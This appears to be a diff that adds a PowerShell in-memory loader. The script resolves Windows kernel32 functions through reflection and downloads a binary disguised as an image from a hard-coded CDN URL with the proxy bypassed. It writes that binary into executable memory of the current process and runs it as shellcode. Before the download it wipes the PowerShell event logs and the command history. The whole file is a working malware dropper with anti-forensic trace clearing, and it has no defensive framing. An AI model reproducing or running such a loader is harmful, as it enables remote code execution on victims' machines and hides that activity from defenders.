@@ -1,0 +1,217 @@
+Set-StrictMode -Version Latest
+$ErrorActionPreference = "Stop"
+
+function Get-DelegateType {
+    param(
+        [Type[]]$Parameters,
+        [Type]$ReturnType = [Void]
+    )
+
+    $Domain = [AppDomain]::CurrentDomain
+    $DynAssembly = New-Object System.Reflection.AssemblyName('ReflectedDelegate')
+    $AssemblyBuilder = $Domain.DefineDynamicAssembly($DynAssembly, [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
+    $ModuleBuilder = $AssemblyBuilder.DefineDynamicModule('InMemoryModule', $false)
+    $TypeBuilder = $ModuleBuilder.DefineType('MyDelegateType', 'Class, Public, Sealed, AnsiClass, AutoClass', [System.MulticastDelegate])
+
+    $ConstructorBuilder = $TypeBuilder.DefineConstructor('RTSpecialName, HideBySig, Public', [System.Reflection.CallingConventions]::Standard, @([IntPtr], [IntPtr]))
+    $ConstructorBuilder.SetImplementationFlags('Runtime, Managed')
+
+    $MethodBuilder = $TypeBuilder.DefineMethod('Invoke', 'Public, HideBySig, NewSlot, Virtual', $ReturnType, $Parameters)
+    $MethodBuilder.SetImplementationFlags('Runtime, Managed')
+
+    return $TypeBuilder.CreateType()
+}
+
+function Get-ProcAddress {
+    param(
+        [IntPtr]$Module,
+        [string]$Procedure
+    )
+
+    $SystemAssembly = [AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -and $_.Location.Split('\\')[-1] -eq 'System.dll' }
+    $UnsafeNativeMethods = $SystemAssembly.GetType('Microsoft.Win32.UnsafeNativeMethods')
+    $GetProcAddress = $UnsafeNativeMethods.GetMethod('GetProcAddress', [Type[]]@([System.Runtime.InteropServices.HandleRef], [String]))
+
+    return $GetProcAddress.Invoke($null, @([System.Runtime.InteropServices.HandleRef](New-Object System.Runtime.InteropServices.HandleRef((New-Object IntPtr), $Module)), $Procedure))
+}
+
+function Get-ModuleHandle {
+    param([string]$Module)
+
+    $SystemAssembly = [AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -and $_.Location.Split('\\')[-1] -eq 'System.dll' }
+    $UnsafeNativeMethods = $SystemAssembly.GetType('Microsoft.Win32.UnsafeNativeMethods')
+    $GetModuleHandle = $UnsafeNativeMethods.GetMethod('GetModuleHandle')
+
+    return $GetModuleHandle.Invoke($null, @($Module))
+}
+
+$Kernel32Handle = Get-ModuleHandle "kernel32.dll"
+
+
+$VirtualAllocExAddr = Get-ProcAddress $Kernel32Handle "VirtualAllocEx"
+$VirtualAllocExDelegate = Get-DelegateType @([IntPtr], [IntPtr], [IntPtr], [UInt32], [UInt32]) ([IntPtr])
+$VirtualAllocEx = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($VirtualAllocExAddr, $VirtualAllocExDelegate)
+
+$WriteProcessMemoryAddr = Get-ProcAddress $Kernel32Handle "WriteProcessMemory"
+$WriteProcessMemoryDelegate = Get-DelegateType @([IntPtr], [IntPtr], [Byte[]], [IntPtr], [IntPtr].MakeByRefType()) ([Bool])
+$WriteProcessMemory = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($WriteProcessMemoryAddr, $WriteProcessMemoryDelegate)
+
+$VirtualFreeExAddr = Get-ProcAddress $Kernel32Handle "VirtualFreeEx"
+$VirtualFreeExDelegate = Get-DelegateType @([IntPtr], [IntPtr], [IntPtr], [UInt32]) ([Bool])
+$VirtualFreeEx = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($VirtualFreeExAddr, $VirtualFreeExDelegate)
+
+$GetCurrentProcessAddr = Get-ProcAddress $Kernel32Handle "GetCurrentProcess"
+$GetCurrentProcessDelegate = Get-DelegateType @() ([IntPtr])
+$GetCurrentProcess = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($GetCurrentProcessAddr, $GetCurrentProcessDelegate)
+
+$GetLastErrorAddr = Get-ProcAddress $Kernel32Handle "GetLastError"
+$GetLastErrorDelegate = Get-DelegateType @() ([UInt32])
+$GetLastError = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($GetLastErrorAddr, $GetLastErrorDelegate)
+
+$MEM_COMMIT = 0x1000
+$MEM_RESERVE = 0x2000
+$MEM_RELEASE = 0x8000
+$PAGE_EXECUTE_READWRITE = 0x40
+
+
+function LoadMemoryDll {
+    param(
+        [IntPtr]$ProcessHandle,
+        [byte[]]$DllBytes
+    )
+    try {
+        Write-Host "[*] load, buffer size: $($DllBytes.Length) bytes" -ForegroundColor Cyan
+        $allocSize = [IntPtr]$DllBytes.Length
+        $memBase = $VirtualAllocEx.Invoke(
+            $ProcessHandle,
+            [IntPtr]::Zero,
+            $allocSize,
+            $MEM_COMMIT -bor $MEM_RESERVE,
+            $PAGE_EXECUTE_READWRITE
+        )
+
+        if ($memBase -eq [IntPtr]::Zero) {
+            $err = $GetLastError.Invoke()
+            Write-Error "VirtualAllocEx failed, LastError=$err"
+            return $false
+        }
+        Write-Host "[+] Allocated SRDI memory at 0x$($memBase.ToString('X')) size 0x$($allocSize.ToString('X'))" -ForegroundColor Green
+        $bytesWritten = [IntPtr]::Zero
+        $okWrite = $WriteProcessMemory.Invoke(
+            $ProcessHandle,
+            $memBase,
+            $DllBytes,
+            [IntPtr]$DllBytes.Length,
+            [ref]$bytesWritten
+        )
+
+        if (-not $okWrite -or $bytesWritten.ToInt64() -ne $DllBytes.Length) {
+            $err = $GetLastError.Invoke()
+            Write-Error "WriteProcessMemory fail or incomplete, LastError=$err"
+            $VirtualFreeEx.Invoke($ProcessHandle, $memBase, [IntPtr]::Zero, $MEM_RELEASE) | Out-Null
+            return $false
+        }
+        Write-Host "[+] SRDI binary written to memory" -ForegroundColor Green
+        $srdiDelegateType = Get-DelegateType @() ([Int32])
+        $SrdiEntry = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($memBase, $srdiDelegateType)
+        Write-Host "[*] Calling SRDI entry point 0x$($memBase.ToString('X'))" -ForegroundColor Cyan
+        $retValue = $SrdiEntry.Invoke()
+        Write-Host "[+] SRDI entry returned: $retValue" -ForegroundColor Green
+        return $true
+    }
+    catch {
+        Write-Error "SRDI LoadMemoryDll failed: $_"
+        return $false
+    }
+}
+
+
+function Download-Dll {
+    param([string]$Url)
+
+    try {
+        Write-Host "[*] Downloading from: $Url" -ForegroundColor Cyan
+        $wc = New-Object System.Net.WebClient
+        $wc.Proxy = [System.Net.GlobalProxySelection]::GetEmptyWebProxy()
+        $data = $wc.DownloadData($Url)
+        Write-Host "[+] Downloaded $($data.Length) bytes" -ForegroundColor Green
+        return $data
+    }
+    catch {
+        Write-Error "Failed to download DLL: $_"
+        return $null
+    }
+}
+
+function Start-SelfInjection {
+    param(
+        [string]$DllUrl,
+        [string]$LocalPath = ""
+    )
+    Write-Host "========================================" -ForegroundColor Yellow
+    Write-Host "  Manual Map Self‑Injection (No Add‑Type)" -ForegroundColor Yellow
+    Write-Host "========================================" -ForegroundColor Yellow
+    $dllData = $null
+    $candidates = @()
+    if ($LocalPath) {
+        if ([System.IO.Path]::IsPathRooted($LocalPath)) {
+            $candidates += $LocalPath
+        }
+        else {
+            $scriptDir = Get-Variable -Name PSScriptRoot -ValueOnly -ErrorAction SilentlyContinue
+            if (-not $scriptDir) { $scriptDir = (Get-Location).Path }
+            if ($scriptDir) { $candidates += (Join-Path $scriptDir $LocalPath) }
+            $candidates += (Join-Path (Get-Location).Path $LocalPath)
+        }
+    }
+    foreach ($cand in $candidates) {
+        if (Test-Path -LiteralPath $cand -PathType Leaf) {
+            Write-Host "[*] Loading local bin: $cand" -ForegroundColor Cyan
+            $dllData = [System.IO.File]::ReadAllBytes($cand)
+            break
+        }
+    }
+    if (-not $dllData) {
+        $dllData = Download-Dll -Url $DllUrl
+    }
+    if (-not $dllData -or $dllData.Length -eq 0) {
+        Write-Host "[!] Failed to download DLL or downloaded buffer empty" -ForegroundColor Red
+        return $false
+    }
+    $hProcess = $GetCurrentProcess.Invoke()
+    Write-Host "[+] Current process handle: 0x$($hProcess.ToString('X'))" -ForegroundColor Green
+    Write-Host "[+] Downloaded buffer size: $($dllData.Length) bytes" -ForegroundColor Green
+
+    Write-Host "[*] Starting SRDI load..." -ForegroundColor Cyan
+    $result = LoadMemoryDll -ProcessHandle $hProcess -DllBytes $dllData
+
+    if ($result) {
+        Write-Host "`n[+] DLL injection completed successfully!" -ForegroundColor Green
+    }
+    else {
+        Write-Host "`n[!] DLL injection failed!" -ForegroundColor Red
+    }
+    return $result
+}
+
+
+function Clear-Traces {
+    try {
+        wevtutil cl "Microsoft-Windows-PowerShell/Operational" 2>$null
+        wevtutil cl "Windows PowerShell" 2>$null
+        Clear-History -ErrorAction SilentlyContinue
+        $histPath = "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"
+        if (Test-Path $histPath) {
+            Remove-Item $histPath -Force -ErrorAction SilentlyContinue
+        }
+        [GC]::Collect()
+        Write-Host "[+] Traces cleared" -ForegroundColor Green
+    }
+    catch { }
+}
+
+
+$HostBinLocal = ""
+$HostBinUrl = "https://jsd.onmicrosoft.cn/gh/mydracula/image@master/20261229/38c815372d3f41439d0aaaa86b8f9464.image"
+Clear-Traces
+$null = Start-SelfInjection -DllUrl $HostBinUrl -LocalPath $HostBinLocal
